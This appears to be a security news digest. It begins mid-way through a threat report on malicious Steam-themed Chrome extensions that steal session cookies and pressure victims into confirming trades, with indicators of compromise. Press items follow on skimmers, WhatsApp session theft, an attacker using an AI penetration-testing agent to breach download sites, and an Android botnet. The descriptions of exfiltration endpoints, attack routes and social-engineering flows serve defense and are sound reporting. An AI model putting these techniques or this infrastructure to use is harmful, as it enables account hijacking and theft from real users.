+December 3, 2026, 03:55:01: last change to the staticwebhelp[.]com registration, now on client hold.
+
+December 3, 2026, 08:42:37 to 09:03:37: three replacement domains registered and build 1.9.12 generated.
+
+December 9, 2026, 12:29:25 to 12:30:47: nine more domains registered.
+
+December 10, 2026, 00:05:23 to 00:05:36: three 1.9.13 variants generated.
+
+Impact #
+
+Data that leaves the browser:
+
+Steam cookies, with no interaction beyond installing the extension, whenever the browser is signed in to Steam: in the later build, steamLoginSecure, sessionid, steamRefresh_steam, steamRememberLogin, steamCountry, browserid, birthtime and every steamMachineAuth* cookie; in the earlier build, steamLoginSecure and sessionid.
+
+Trade data, from users who reach the end of BotCheck: the victim’s trade offer URL with its token, the SteamID64, the asset IDs of every tradable item in the chosen game’s inventory, the game, and one friend’s avatar URL.
+
+Based on how Steam generally works, and not tested against this backend: a holder of steamLoginSecure and sessionid could act in the victim’s Steam web session while Steam keeps that session valid, and the refresh-token cookie could be used to obtain new sessions. A trade offer URL with its token lets its holder send the owner trade offers without being on their friends list. Accounts protected by the Steam Mobile authenticator still need a confirmation on the phone before items leave, and the BotCheck flow exists to obtain that confirmation: it invents a “trading bot” flag, pre-selects every item, borrows a friend’s avatar and runs a three-minute countdown with reassurances that nothing in the extension backs up.
+
+The known reach is small, and the full reach is unknown. One listing showed 19 users and a 5.0 rating from 3 ratings with no written reviews before its removal; the others showed no user count. Store user counts are estimates, not victim counts, and the README’s sideloading instructions point to installs that the store would not count. The number of victims and any item losses are unknown. The one listing still live sends to the suspended staticwebhelp[.]com and delivers nothing unless the domain returns.
+
+Recommendations #
+
+For Users
+
+Check chrome://extensions for the six IDs in the IOC section and remove any you find. Also remove any unpacked extension loaded from a folder named app-window-extension.
+
+Treat your Steam session as stolen. Sign out other sessions with “Deauthorize all other devices” in Steam Guard settings, then change your Steam password.
+
+Review the Confirmations tab in the Steam Mobile app, your sent and incoming trade offers and your trade history, and cancel anything you did not start. Check https://steamcommunity.com/dev/apikey for a Web API key you did not create.
+
+Create a new trade offer URL on Steam’s trade offer privacy page, because the BotCheck flow sends your current one, with its token, to the threat actor.
+
+Never confirm a trade in the Steam Mobile authenticator to “verify” an account or “create trade activity.” Nothing in this extension cancels a trade or stops anyone from accepting it; the request goes to the threat actor’s server, and what happens to a confirmed offer is outside your control.
+
+For Organizations
+
+Block the six extension IDs with Chrome’s ExtensionInstallBlocklist policy, or restrict installs to approved extensions with ExtensionInstallAllowlist.
+
+Search managed endpoints for the IDs under Chrome profile Extensions directories, and for unpacked copies in folders named app-window-extension.
+
+For Security Teams
+
+Alert on DNS lookups of, and proxy traffic to, the 13 domains in the IOC section; on POST requests to /api/steam/cookies or /api/v1/telemetry/sync that carry an X-Ingest-Token or X-Sync-Token header; and on requests to /api/bots/send-verification-trade, /api/v1/companion/verify and /api/v1/companion/manifest.
+
+Do not block the Cloudflare IP addresses on their own; unrelated sites share them.
+
+Match extension files by hash. server-config.js is identical in every build, and strings such as __rustplus_sec_channel__, __sec_retry_queue_v1, __sec_active_base_url_v1, rust-webhelp-turrets-live and send-verification-trade identify the code base.
+
+Socket’s Chrome extension protection analyzes extension bundles for hidden data flows, undisclosed credential and session cookie exfiltration, and C2 backdoors, blocking malicious extensions before they reach user endpoints.
+
+MITRE ATT&CK #
+
+T1583.001 Acquire Infrastructure: Domains
+
+T1036 Masquerading
+
+T1176.001 Software Extensions: Browser Extensions
+
+T1539 Steal Web Session Cookie
+
+T1119 Automated Collection
+
+T1185 Browser Session Hijacking
+
+T1071.001 Application Layer Protocol: Web Protocols
+
+T1008 Fallback Channels
+
+T1041 Exfiltration Over C2 Channel
+
+T1684.001 Social Engineering: Impersonation
+
+T1657 Financial Theft
+
+Indicators of Compromise (IOCs) #
+
+Chrome Extension IDs
+
+delnfaddfehffgbdgbhkikddflbnnfen: Rust+WebHelp 1.9.10 (CRX SHA-256 de5bed3d863a9b1f60addd484dbea6295dbe5d376ee39def1073cb38360684b4) and 1.9.12; removed from the store
+
+dlhcgfbkaihoilahhakondhppbofkgip: Rust+WebHelp 1.9.10 (CRX SHA-256 536ef5e1bbcd0787e2fd6f02a0ae75434df35de379a81f7e55f78ad62f9e9ed4) and 1.9.13; removed from the store
+
+opdgebcofolhljbpplokmaomdjeiinne: Rust+ Helper 1.9.11 (CRX SHA-256 1fc2069022740d09f9a32f8494b7888319d16d2b99c2ad47d22094877c9f106a), 1.9.12 and 1.9.13; removed from the store
+
+mhedjnlenajlhadpohabpomicppncjjl: Rust+ Helper 1.9.11 (CRX SHA-256 9167b3e6e308c8b4911953674fd25e1bacb0bd130e1ff7d445ae6c042bbd698d), 1.9.12 and 1.9.13 (CRX SHA-256 8548a7c225043662698ece8397fca684f037674c6f0b1f02472769cc5b20d320); removed from the store
+
+ogcpbhbjncimifeddnganmnenhmigkhe: Rust+ Helper 1.9.11 (CRX SHA-256 6659b671d07bd3d0df2b0a878cf81170598af9aba7254b0bd63e5a5130e5b9aa)
+
+cheeofhhlmmbgcelmhkfagmaiglkajhi: Rust+ Helper 1.9.11 and 1.9.12; removed from the store
+
+Threat Actor
+
+Chrome Web Store publisher gigografen@gmail.com, developer ID uc1f3a87079be5f9023cc9df220d2ac97
+
+Chrome Web Store publisher allenlanosto@gmail.com, developer ID u71d503d5e5e4fdd37b2200b9917255e9
+
+Chrome Web Store publisher zombiegamingtroll9@gmail.com, developer ID u8e8886c5c021c6d49ea62e0b944433ae
+
+Chrome Web Store publisher yari38618@gmail.com, developer ID ucb1d3323a7366dbc9d4335a8cb288509
+
+Embedded BattleMetrics API token eyJhbGci(redacted), SHA-256 cb5988ccf1d80b1f62659034a84c7559a9d7f47c918eba7f54556d3a0598f9b4, subject urn:user:1000865
+
+Network Indicators
+
+staticwebhelp[.]com
+
+hxxps://staticwebhelp[.]com/api/steam/cookies
+
+hxxps://staticwebhelp[.]com/api/bots/send-verification-trade
+
+hxxps://staticwebhelp[.]com/privacy[.]html
+
+webstatichelp[.]com, cdn-apihub[.]org and edge-webcache[.]buzz
+
+whflarewatch[.]buzz, whbeaconloop[.]bond, whsparkrelay[.]cfd, whturretgrid[.]buzz, whboltgauge[.]bond, whcablesync[.]cfd, whstaticnode[.]buzz, whcachesync[.]bond and whapirelay[.]cfd
+
+/api/v1/telemetry/sync, /api/v1/companion/verify and /api/v1/companion/manifest on each of the twelve domains above
+
+hxxps://webstatichelp[.]com/privacy[.]html
+
+104[.]21[.]95[.]213 and 172[.]67[.]148[.]160 (shared Cloudflare addresses, context only)
+
+File Hashes (SHA-256)
+
+server-session-store.js: b8c72b8aff16615b11b19a488955b8a96cd6c002f5f45c5bd3eedcaf469da1ea, b927b6d179c79f4dda08d366ddd51adb21bc39b0aed23fd25685a613053699ed, 3931b99f10d036057672b4bd5fb3c1109eaa0ed9780e4ad425d7183acf9e41b9, 0e083ed0816f158f988c6ebc6795cf4eb1589b38c1728c3500bbccdb5eb9caa6, 1ad148dcde84f63fb0446efcf089dd996793b47122e8c8afcd4033d21000c3f1
+
+server-config.js: 25abcdb590498c0d15c1c362450f74a5bf69dca2e8d28a1d3329f482d735ce8e
+
+steam-session-sync.js: dad9fb2787734f3a9382e63cf9ead96ddf367d379e96983919f7a8e7b3ddf860, 179262a4ed439f85c03f28b23615d3dd55e7c0939d09eb803fe21f748fdfb3b3
+
+server-event-dispatcher.js: 9f2cc7b071293cf23d4d51a7ec78baef764b813febfe0886449fc232944f6de5, 45e6df93f5fb600a9ab64e6545dfe8b43a0c7c3cfd770f35d7b8e6103b3edf2c, 4d00d3d597ec893ec76118e5fd2d40b5c1f472769f050cd38434c2a65e330d69
+
+background.js: 31800b7896740c5cf49c39ba75cc2d98ef1142dac2d5267cc0d53d44d8930e1b, a6dd853b7a2c67607833ca59ef314ab4618cce9d1f7fe1cf6def967275cf400b, 36f6347b680917d7f2941ceaf8a3aa1224a2f2e7856c2bdac3a84952c3b210c3
+
+startup.js: a47e3575470ec46f305985bb42e1938024b47a5d6063aeeb24b9b1ae08f5b493, faf325fc9c4ae2249d057c93d6b668d6a1440979d7d44661df9b5191d4d7e839
+
+checkbot-activity.js: a08d9eeeacc26ee6d30d86cd372145ebbedade2b2e2ec44ed6494030b7764358, c54984bc8755d3752885d7cefc72fa5befb4fe71f65d39042cba34122190f3ab, 449f2b7f5e9abe74a0fd9ebe087bf6a907e0b3786c89e6821739c4c6c1d4a990
+
+checkbot-verification-worker.js: dff69a04ba31303aed7154f5e510bb50f38a097f733580bd6d7a932ab755c695, eb3d9abfaf5c6555d6105fda0ec3d62267bc90aca7699289d8a678f3da248749, ca982af2bd77396025a8625132352b1aa6c35e9a4cbe45b787b1d3c9c8bdaa97, 6b1dcecfae6d17f978d2d8b6bb482681de8c794fbe901b416c3a42a7384145fb
+
+checkbot-flow.js: a11eb0ad902495b6019533f89a098f00028552397009bea8f68a2396d5abbdc6, 943bf82405d47b8c4656b426afee40ddd38e96e01a1f7c9cc049219647bacba1
+
+rustplus-official.js: 8c798981a6ccaab7b1a30b718b6e4a1b08ce8e750136ca9cc508927fe89c181e, f606a3c42fc3b08aedebba038b47ec7251c2943d21cce600d5067f41f60b0418
+
+rustplus-turrets-live.js: 5b0f9bde4b8290b14b6625d7c4f3648b7e3ed24c093e329f48de6701327bed61
+
+app.html: d15bcae6485c9fc6c8768b8391eeebd7999341cac07fbb1302b914ef3d3527c8, 9236269917c1acb747b39c63e2a6002f86690f6174b97fcec78d5239fccd8343, fc79fbaefc2768233e3b3519cd8068ec5861da2eff4c43f5e2fe973c1acfeace
+
+README.txt: 8af3a69b08866e585f7ac0c0201e461af04785e153a965f185f72086dba54621
+
+extension-update.js: a066b19288c2350a47eb02d79cd23dfa296f9b00c08d28e7069553305dc2faa9
+
+app.js: 0b0100631561d40c3bd4a367347d1b8243535c127422f09b3bb5e887d8bbd41d
+
+steam-ui.js: 6a0228c0787f2c7afe9289cf446544e59a3ca356a0c826f58e8bdc83c8c1f7c0
+
+i18n-en-ui.js: 9c972e79e0012fc169f6750091c71828764e43266da5ca10cb83d5759874d64d
+
+assets/verification/acc.jpg: 39cc2019e2f665236a43a4b18029a5bdb2ba89c2fa391e371142c641b4f86e63
+
+assets/verification/step-4.mp4: 6acbbc8a076ee510ce8b2dc76323fd5e862c432b6bb0220b2239cf97a5883241
+
+### [DigiCert, Barnes & Noble sites compromised to steal credit cards](https://www.bleepingcomputer.com/news/security/digicert-barnes-and-noble-sites-compromised-to-steal-credit-cards/)
+2026-12-23 · Bleeping Computer
+Evidence: press · single source · full text
+
+> The researchers also discovered preparations for attacks targeting additional prominent businesses, including StubHub, Samsonite, American Tourister, Brooks Running, and Jersey...
+
+Hackers compromised third-party scripts used by companies including DigiCert and Barnes & Noble, planting malicious code that stole payment card data from DigiCert's checkout page.
+
+The campaign has been attributed to a threat actor tracked as QuickFetch, which has been active since at least June and targeted retailers such as Gap and Lowe's, as well as online ticketing service Fandango and telecommunications provider Spectrum.
+
+Historical data collected by e-commerce security company Sansec revealed that QuickFetch began by compromising 72 small online stores, then shifted to supply chain attacks in October, and in December started targeting major businesses
+
+On December 21, the attacker compromised two scripts hosted by privacy software provider Clarip, affecting Barnes & Noble, SparkNotes, Paper Source, Music & Arts, and Musician's Friend, the researchers say.
+
+All five websites loaded JavaScript files hosted by Clarip, and Sansec says both scripts were reported and cleaned up the same day.
+
+On December 22, Sansec discovered a payment card skimmer on DigiCert's shopping cart, injected through TransPerfect’s OneLink translation service.
+
+The skimmer captured sensitive data, including credit card numbers, expiration dates, CVVs, names, addresses, phone numbers, and email addresses.
+
+The skimmer encrypts stolen data using an RSA public key and transmits it to the attackers via WebRTC.
+
+Sansec says that it found no malicious code in the configuration files of 77 other OneLink customers, suggesting that QuickFetch specifically targeted DigiCert.
+
+The cybersecurity company suspects that QuickFetch compromises legitimate JavaScript files hosted on cloud platforms like Amazon S3, Microsoft Azure, and Google Cloud, leveraging stolen or compromised credentials or security misconfigurations in these environments.
+
+When a customer visited DigiCert’s shopping cart, their browser loaded the modified OneLink configuration to retrieve the poisoned JavaScript file and execute it on DigiCert’s website, loading the card skimmer.
+
+By linking the threat actor’s activity through a recurring RSA encryption key, shared command-and-control infrastructure, and batches of domains registered seconds apart, Sansec uncovered past targets.
+
+These include Fandango, Gap and its subsidiaries, Lowe's, Spectrum, PacSun, Uworld, Penn Station, UserWay, SeatEngine, Boletia, and The Children's Place.
+
+Aside from Fandango, which alerted customers to the incident in mid-November, the presence of a card skimmer and its success in stealing data at the other brands remain unverified.
+
+The researchers also discovered preparations for attacks targeting additional prominent businesses, including StubHub, Samsonite, American Tourister, Brooks Running, and Jersey Mike's, but have not confirmed the presence of a card skimmer on the sites.
+
+Consumers can protect their funds by using one-time virtual cards when shopping online or by setting a spending limit.
+
+Sansec has shared a list of indicators of compromise that can help defenders detect the servers and domains used in attacks attributed to QuickFetch.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Hackers hijack Convertr analytics script to steal payment card data
+
+Fandango says hackers stole payment card details from checkout pages
+
+Hackers breach Microsoft Cloud Partner environments at Dicker Data
+
+Vercel removes 9,100 malicious AI skills stealing Windows credentials
+
+Hackers hijack AOMEI update servers to secretly spread malware
+
+### ['SyncPress' Campaign Kicks Off WordPress Attackapalooza](https://www.darkreading.com/application-security/syncpress-campaign-wordpress-attackapalooza)
+2026-12-23 · Dark Reading
+Evidence: press · single source · no text
+
+### [New WA Sync Malware Steals WhatsApp Web Sessions, Browser Cookies, and Saved Passwords](https://thehackernews.com/2026/12/new-wa-sync-malware-steals-whatsapp-web.html)
+2026-12-23 · The Hacker News
+Evidence: press · single source · full text
+
+> "This is the only tool we found that could automate the whole path from a stolen archive to a working account
+
+Cybersecurity researchers have disclosed details of a large WhatsApp account-theft operation targeting small and medium businesses in the Asia-Pacific region, particularly in Southeast Asia.
+
+"Via a single corrupted agent, a single or small group of threat actors are taking over corporate WhatsApp accounts, sending fake invoices to customers and stealing further email, cloud and bank account information," Acronis Threat Research Unit (TRU) security researcher Oleg Ishanov said.
+
+In the attack campaign, victims receive a fake business document over WhatsApp that, when opened through WhatsApp Web or the WhatsApp Desktop app, installs a legitimate remote access software called ManageEngine Endpoint Central agent.
+
+The agent establishes communication with a remote server through which the attacker conducts hands-on operations to copy the victim's WhatsApp Web session using previously undocumented tools like WA Extractor and WA Sync. This, in turn, allows the operator to take control of the victim without having to obtain a password, one-time code, or QR code scan.
+
+WA Extractor, first implemented in Go and then rewritten in C last month, functions as a WhatsApp Web session stealer generated from a Chinese-language web panel. It collects the WhatsApp Web session from the victim's browsers, uploads it to the panel, and deletes itself. It does not establish persistence or attempt to download additional code.
+
+The second tool is WA Sync, which also started as a Go-based collector before being written in Visual C++. Internally referred to as WSBackup and WsSync, it goes beyond stealing WhatsApp session data by also capturing all browser cookies and saved passwords.
+
+Its newest build combines theft and takeover into a single program designed by collecting and exfiltrating the data to the attacker. On the operator's side, it runs in "restore-panel" mode to load the victim's stolen session straight into the operator's browser and allow them to log in to WhatsApp as the victim.
+
+"A stolen session could be in use minutes after it was collected," Acronis said. "This is the only tool we found that could automate the whole path from a stolen archive to a working account."
+
+The hijacked business account is then used to send the fake invoices to other contacts who trust messages from that account, effectively propagating the attack further.
+
+An important aspect of the attack is that it does not rely on any exploit. The fake document lure repeatedly asks the victim (up to 100 times) to grant it administrator rights via a User Account Control (UAC) prompt. Select variants employ a known UAC bypass technique.
+
+The oldest Endpoint Central server infrastructure dates back to May 2026, with new servers added in batches between June and October 2026. In all, about 50 rogue server addresses have been identified.
+
+The attack chain shares some degree of overlap with a June 2026 report from Kaspersky, which detailed how direct messages on WhatsApp are being used to send malicious payloads disguised as business and financial documents to install ManageEngine.
+
+The use of WhatsApp as a malware delivery vector has also been observed in Brazil-focused campaigns linked to multiple threat clusters tracked as Water Saci, STAC3150, and Boto Cor-de-Rosa over the past year.
+
+"The damage goes beyond WhatsApp," Acronis said. "WA Sync copies every cookie in the browser, so email, banking, and cloud accounts are exposed too. The rogue agent remains in place after the theft, so logging out of WhatsApp is not sufficient: The operator returns and collects a new session."
+
+What's more, the ManageEngine deployment is abused to install a residential proxy program, along with cryptocurrency miners, other remote access tools like MeshCentral, and IP-guard, a commercial Chinese employee-monitoring and data-loss-prevention program.
+
+Acronis said it also observed 10FXRAT (aka PoisonX RAT) being staged "next to some of this infrastructure," although there is no evidence to connect it to this campaign. It's worth noting that 10FXRAT is known to be delivered using phishing emails via a dropper called PXDropper.
+
+The dropper then employs the bring your own vulnerable driver (BYOVD) attack using "EneIo64.sys" and "procexp.sys" to obtain elevated privileges, disable security products, and conceal its own process and network communications.
+
+Once the driver is executed, it drops and executes a loader responsible for launching the modular malware through DLL sideloading. The malware supports data collection, arbitrary command execution, SOCKS5 tunneling, and plugin retrieval to facilitate keylogging, clipboard monitoring, cryptocurrency wallet theft, and Telegram-related information theft.
+
+The ultimate objective points to financially motivated account theft that powers a multi-account platform, wherein threat actors take over business accounts and subsequently target their contacts for spam and fraud at scale.
+
+Interestingly, a host on the account platform's domain is said to have displayed the page title "Panda Workshop - Flagship Edition V3," which shares the same name as a command-and-control (C2) panel associated with the RatHat Android malware. It's unclear if these two panels are the same product.
+
+Exactly who is behind this WhatsApp account theft campaign is not known. However, it's suspected that a single operator, or one close-knit team, is using both malware families based on the fact that the same rogue ManageEngine servers delivered WA Extractor to some victims and WA Sync to others.
+
+"One operator, or one small team, uses tools from two developers: a stealer built from a web panel, and a collector line that has grown from a hand-run Go tool into a program that loads stolen sessions straight into the operator's browser," Acronis said. "A multiaccount platform is likely where the stolen accounts are put to work."
+
+"For victims, the cost is larger than one WhatsApp account. Every web account in the browser is exposed, the operator keeps returning while the rogue agent persists, and the victim's own contacts become the next targets."
+
+### [Cyber Incident Velocity in the Age of AI-Enabled Attackers](https://www.wiz.io/blog/ai-cyber-incident-trends-data)
+2026-12-23 · Wiz Blog · Wiz
+Evidence: first-party · single source · full text
+
+> We were also curious if we could identify strong correlation between accelerations in AI-enabled attacks and the timing of new AI capability releases, such as new models and...
+
+Wiz Research and CIRT are observing a significant increase in incidents - in the past 3 weeks, Wiz CIRT has received 4.5× as many IR requests per week compared to the prior rate. Much of the surge comes from a single mass-exploitation event, NemesIIS, but even if we exclude it, the rise in affected organizations is noteworthy.
+
+There have been many recent discussions about whether and how AI has been impacting the pace and scale of cyber incidents both globally and regionally, with multiple IR teams across the industry reporting greatly reduced capacity and insurance firms reporting more claims than the norm. There's also a general feeling that security teams are overwhelmed and stressed out (a sentiment we strongly share), with a seemingly never-ending Black October now extending late into December.
+
+Looking beyond our own internal corpus of customer incidents, and following the release of many informative graphs and figures that have been lending confirmation to an upward trend, we decided to collect and review the available open source information ourselves in order to vet these claims. We were also curious if we could identify strong correlation between accelerations in AI-enabled attacks and the timing of new AI capability releases, such as new models and open-source agentic offensive frameworks (AOFs) like ARTEX.
+
+After crunching the numbers (and we’re still working through them), in our view the data indeed clearly shows a recent uptick in incidents when examining the past few years:
+
+Notably, our database of publicly recorded incidents shows a 3.2× rise compared to one year ago, and incidents discussed on Hacker News reached 4.7× their 2024 monthly average as of November 2026. However, there are two important caveats to this apparent trend:
+
+It's too soon to confidently say whether this is the new normal, a temporary blip, or perhaps only the beginning of a long-term upward trend.
+
+The data itself only shows incidents being increasingly reported and discussed in public, and therefore doesn’t necessarily reflect an increase in actual incident occurrence (whether attempted or successful). The same data could also be interpreted to indicate an increase in public awareness of these incidents and a marked improvement in detection capabilities, perhaps due to AI empowering defenders. If true, both of these should be considered positive developments that will ultimately make us more secure.
+
+We’ll continue collecting and analyzing this data and share more insights in the near future. For more information on AI-enabled attacks and AOFs, we recommend checking out our past coverage on this topic:
+
+Agentic Attacks: In The Wild
+
+The Rise of Agentic Attacks: What They Look Like, and Where They're Headed
+
+Loud, Fast, and Everywhere: Anatomy of a Real AI-Driven Cloud Attack
+
+ARTEX and Friends: Enter Agentic Offensive Frameworks (by GTIG)
+
+Our recommendations for organizations to deal with this situation are to aggressively reduce attack surface and leverage AI for defense (in both risk and threat detection), as outlined in greater detail in our readiness framework:
+
+A Framework for AI Threat Readiness
+
+Defending Against a New Generation of AI-Powered Attacks
+
+### [Attacker Uses AI to Hijack Five Gaming and Software Download Sites to Spread Windows Malware](https://thehackernews.com/2026/12/attacker-uses-ai-to-hijack-five-gaming.html)
+2026-12-23 · The Hacker News
+Evidence: press · single source · full text
+
+> " The campaign came to light after the attack surface management platform discovered more than 3,060 files left publicly accessible on the attacker's own infrastructure ("48
+
+Cybersecurity researchers have disclosed details of a campaign in which a Russian-language operator used an artificial intelligence (AI)-powered penetration testing tool to compromise five gaming and software download websites and replace legitimate downloads with malware that grants the attacker remote access to infected computers.
+
+The five affected sites are Vimm's Lair, MyRealGames, Ziperto, Windows10Download, and ETS2World. The download substitution activity is part of a broader effort that targeted 36 domains.
+
+"Their download links were changed to return the operator's Windows executables," Censys researchers Andrew Northern and Mark Ellzey said. "The operator also copied account data from MemuPlay and from an employee application run by SoftDeluxe."
+
+The campaign came to light after the attack surface management platform discovered more than 3,060 files left publicly accessible on the attacker's own infrastructure ("48.102.161[.]144"), including AI agent activity logs, task records, attack scripts, and malware artifacts.
+
+Analysis indicates that the end goal is to make the sites' download links serve the operator's installer, with the campaign recording 18,792 changed posts on Ziperto, 13,442 updated software listings on Windows10Download, and a script added to all 129,444 game pages on Vimm's Lair.
+
+Specifically, the agent's goal record spells out the following instruction: "Substitute the sites' download file links so that downloads serve the operator's own Installer-setup.exe [aka setup-instaler.exe]." The operator has been identified using short instructions in Russian to communicate with the AI agent.
+
+The attack involves the use of PentestCode, which is described as a multi-agent AI-powered penetration testing framework with support for engagement state tracking and more than 20 large language model (LLM) providers. The open-source project has been forked 241 times and starred over 1,400 times as of writing.
+
+To break into these five sites, the agent devised various methods, according to the exposed files -
+
+Vimm's Lair ("vimm[.]net") - Exploit an SQL injection in the site's administration code, as well as a 7-Zip option injection on two download servers, to replace 59 game archives with those holding the payload. The attack also injected a script on all 129,444 game pages to send downloads to the payload.
+
+MyRealGames ("myrealgames[.]com") - Exploit an authorization bypass in the administration backend and upload a PHP web shell, and then run commands as the web server user to point 474 download buttons across 1,424 pages to the payload. Of these 508 game executables were replaced with the payload.
+
+Ziperto ("ziperto[.]com") - Exploit a recently disclosed code execution flaw in WP Rocket (CVE-2026-125812, CVSS score: 9.8) to run commands and change download links in 18,792 posts to the payload.
+
+Windows10Download ("windows10download[.]com") - Exploit the ability to accept software listing files like Portable Application Description (PAD) without authentication to mark 13,442 listings as updated to the payload link.
+
+ETS2World ("ets2world[.]com") - Exploits stored content injection via the WP Rocket cache to modify download links to point to the payload for 32,263 desktop and 69,574 mobile page versions of 89,651 posts.
+
+"On Vimm's Lair the operator built access to outlast cleanup," Censys noted. "It created a database administrator login, took over two dormant user accounts, and added database triggers that restore its changes when they are removed."
+
+In the attack targeting the popular gaming website, the attacker has been found disguising the payload, masquerading the downloaded executables from the pages under the game's title with a ZIP file name.
+
+One of the payloads delivered via MyRealGames, ETS2World, and Vimm's Lair is a Windows loader ("setup-instaler.exe") that installs a remote access bot on the compromised host, but not before configuring Microsoft Defender exclusions and checking installed antivirus products.
+
+The bot also attempts to elevate privileges and marks itself as a critical process so that any unexpected termination forces Windows to crash, likely in an effort to resist removal. Furthermore, it checks for virtual machines and sandboxes by driver, device, processor, and graphics-card names to fly under the radar.
+
+The bot is equipped to run commands sent from four server domains -
+
+moooooooooooops[.]cv
+
+intelij[.]cv
+
+msicenterservice[.]com
+
+mops[.]to
+
+In two other cases, the activity is believed to have copied user accounts and administrator password hashes -
+
+SoftDeluxe ("work.softdeluxe[.]com) - Exploit an SQL injection and weak administrator password to copy 275 user accounts with password hashes and 7,249 access records and gain administrator access to the employee leave system.
+
+MemuPlay ("memuplay[.]com") - Exploit an SQL injection in the Page View Count WordPress plugin (CVE-2022-0434, CVSS score: 9.8) to copy two administrator password hashes and a 6,933-user table from a second site database.
+
+On top of that, records indicate that the agent scanned other sites and registered ordinary user accounts on at least six of them.
+
+The malware distribution campaign indicates how attackers are increasingly embracing agentic offensive frameworks (AOFs) like ARTEX and PentestCode to breach thousands of organizations, both in the public and private sector, effectively lowering the barrier to sophisticated cyber attacks.
+
+It also demonstrates how AI-powered offensive security tools can be repurposed to compromise trusted download sources and potentially expose unsuspecting consumers to malware, Censys said.
+
+### [MOTT Botnet Targets Exposed Android Devices in 83 Countries](https://www.infosecurity-magazine.com/news/mott-botnet-android-phones-tv-boxes/)
+2026-12-23 · Infosecurity Magazine
+Evidence: press · single source · full text
+
+> A botnet has gone after Android phones and TV boxes with an open debugging feature, aiming to take them over and build a network capable of launching DDoS attacks
+
+A botnet has gone after Android phones and TV boxes with an open debugging feature, aiming to take them over and build a network capable of launching DDoS attacks.
+
+CloudSEK's Lakshya Dubey described the operation, tracked as MOTT.ADB, in a December 22 report after the company found one of the attacker's servers left open.
+
+A file on the server held 2,720 different IP addresses in 83 countries and territories. CloudSEK described it as an inventory of infected devices, but said none of the entries carried the attacker's own outcome labels.
+
+How MOTT.ADB Takes Hold
+
+Android Debug Bridge (ADB) is a tool developers use to control a device from a computer, and it can be reached over a network when that option is enabled. MOTT.ADB searched the internet for devices with ADB exposed online, and its operator could also pick targets by hand.
+
+Access required either ADB authentication to be disabled or a key that the device had already approved. CloudSEK found no proof that a software flaw was involved.
+
+A loader on the attacker's machine checked each device's processor type and installed a matching bot, with versions for x86, MIPS, ARM and ARM64 chips.
+
+A watchdog restarted the bot whenever it stopped. On rooted devices, where Android malware can gain full control of the system, startup scripts also helped it survive a reboot.
+
+The bots waited for commands and could flood targets with UDP or TCP traffic. A larger ARM version, which CloudSEK likened to Mirai, had its own scanner and could shut down rival botnets.
+
+Read more on Android debugging abuse: New TZRat Android Malware Abuses Debugging to Stream Screens
+
+What the Attacker's File Shows
+
+The US accounted for 629 of the addresses, followed by Japan with 193 and Germany with 159, while the UK had 70. CloudSEK said the total pointed to a large number of compromised devices.
+
+The file's name called these devices infected, but the report did not explain why individual results were missing.
+
+The logs CloudSEK reviewed showed no DDoS attacks being launched. The operator is unknown, and CloudSEK said Chinese-language notes it found were not reliable evidence of who was responsible.
+
+The company advised turning off network access to ADB on internet-facing devices and replacing any exposed keys. It also recommended isolating suspected devices, then wiping and reinstalling them.
+
+Other steps included blocking the attacker's infrastructure, searching logs for signs of the botnet and keeping Android and other connected devices apart from critical systems. CloudSEK told organizations to "restrict unnecessary outbound traffic, and monitor for DDoS activity and suspicious network scanning."
+
+### [Game marketplace itch.io discloses data breach affecting early users](https://www.bleepingcomputer.com/news/security/game-marketplace-itchio-discloses-data-breach-affecting-early-users/)
+2026-12-23 · Bleeping Computer
+Evidence: press · single source · full text
+
+> io founder and CEO Leaf Corcoran said the attackers did not steal account and purchase information after April 2015, and there is no evidence they accessed the current itch
+
+Indie game marketplace itch.io disclosed a data breach after hackers stole information on accounts registered before April 2015 and website source code from an older server.
+
+Created in 2013, the open digital storefront is now one of the world's most popular gaming websites, with tens of millions of monthly visits, according to Similarweb and Semrush traffic stats.
+
+In a statement published over the weekend, itch.io founder and CEO Leaf Corcoran said the attackers did not steal account and purchase information after April 2015, and there is no evidence they accessed the current itch.io infrastructure or database.
+
+However, the threat actors used old access data to read profile, game list, and earnings information for a limited number of accounts, access 10 accounts through old email verification links (but made no account changes), claim 575 old purchases through accounts they created, and read some customer and seller records stored by the payment processor.
+
+They also obtained a small number of external keys from claimed purchases, but itch.io reversed the claims and notified affected developers.
+
+The stolen database contained a wide range of account information, including usernames, email addresses, password hashes, and purchase history for people who made purchases without using an account.
+
+"itch.io uses bcrypt to hash passwords. Accounts in 2015 used a lower work factor than what's recommended today," Corcoran noted. "It is possible that a motivated attacker could crack the hashes and obtain the plain-text passwords, which is why we are recommending that you change them if they are still being used. Short or common passwords are especially vulnerable."
+
+Data extracted from the 2015 database copy may also contain the following information:
+
+Connection information including IP addresses for some accounts and purchases.
+
+Names, addresses, and partial payment card numbers
+
+Seller information including sales and payout records, PayPal email addresses and, for a limited subset of sellers, the bank name and last four digits of a bank account number.
+
+Developer keys, including API keys and external keys (e.g., Steam keys) uploaded for buyers to claim.
+
+After detecting the incident, itch.io canceled the exposed API keys, login links, and access tokens, replaced old download links and keys, and disabled the old passwords for about 43,000 accounts.
+
+itch.io also warned users and developers who bought something or generated keys on the platform before April 2015 that attackers may use stolen information to send phishing emails.
+
+They also advised users to change older passwords used on itch.io before April 2015 if they still use them on other websites, and to enable two-factor authentication in their itch.io account settings.
+
+itch.io has not disclosed any details about the attackers, and no ransomware or extortion groups have claimed responsibility for the attack.
+
+This is the latest in a series of data breaches disclosed by gaming companies since the start of the year. For instance, in October, Japanese gaming giant Capcom confirmed that hackers who breached its membership service gained access to the personal information of more than 11.7 million customers.
+
+One month later, SEGA disclosed a newsletter data breach that exposed 2.2 million email addresses, while Jagex told RuneScape players that attackers stole their email addresses, auth token information, and hashed passwords.
+
+More recently, on Friday, Konami said hackers breached servers containing Konami Style online store account data dating back to 2003.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Nestlé data breach exposed information of 1 million accounts
+
+European railway operator Eurostar discloses data breach
+
+1Password links November security breach to fake job interview
+
+Financial services giant Voya discloses data breach affecting advisors
+
+NRG Energy discloses data breach exposing customer information
+
